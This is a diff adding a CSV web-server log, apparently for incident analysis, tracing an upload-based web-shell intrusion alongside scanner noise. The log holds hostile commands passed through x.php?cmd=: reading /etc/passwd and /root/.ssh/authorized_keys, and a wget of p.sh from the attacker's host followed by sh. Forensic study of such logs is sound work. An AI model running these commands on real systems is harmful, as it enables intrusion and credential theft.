@@ -1,0 +1,16 @@
+ts_utc,host,actor,event,note
+2026-10-05T08:10:02 +0000,www,198.51.100.23,GET /shell.php HTTP/1.1,"сканер уязвимостей (404), не причастен"
+2026-10-05T08:10:31 +0000,www,198.51.100.23,GET /x.php HTTP/1.1,"сканер уязвимостей (404), не причастен"
+2026-10-05T08:11:15,www,198.51.100.23,GET /cmd.php HTTP/1.1,"сканер уязвимостей (404), не причастен"
+2026-10-05T08:12:02,www,198.51.100.23,GET /files/x.php HTTP/1.1,"сканер уязвимостей (404), не причастен"
+2026-10-05T08:14:40 +0000,www,203.0.113.50,GET /login.php HTTP/1.1,
+2026-10-05T08:15:12 +0000,www,203.0.113.50,POST /upload.php HTTP/1.1,
+2026-10-05T08:17:44 +0000,www,203.0.113.50,GET /files/x.php?cmd=cat%20/etc/passwd HTTP/1.1,
+2026-10-05T08:19:21 +0000,www,203.0.113.50,GET /files/x.php?cmd=crontab%20-l HTTP/1.1,
+2026-10-05T09:01:55 +0000,www,203.0.113.50,GET /files/x.php?cmd=ls%20-la%20/var/www HTTP/1.1,
+2026-10-05T09:02:30 +0000,www,203.0.113.50,GET /files/x.php?cmd=wget%20http://203.0.113.50/p.sh HTTP/1.1,
+2026-10-05T09:05:11 +0000,www,203.0.113.50,GET /files/x.php?cmd=sh%20p.sh HTTP/1.1,
+2026-10-05T11:14:05 +0300,api,203.0.113.50,GET /login.php HTTP/1.1,
+2026-10-05T11:16:20 +0300,api,203.0.113.50,GET /files/x.php?cmd=whoami HTTP/1.1,
+2026-10-05T12:03:47 +0300,api,203.0.113.50,GET /files/x.php?cmd=cat%20/root/.ssh/authorized_keys HTTP/1.1,
+2026-10-05T12:30:00 +0300,api,10.20.30.40,GET /health HTTP/1.1,
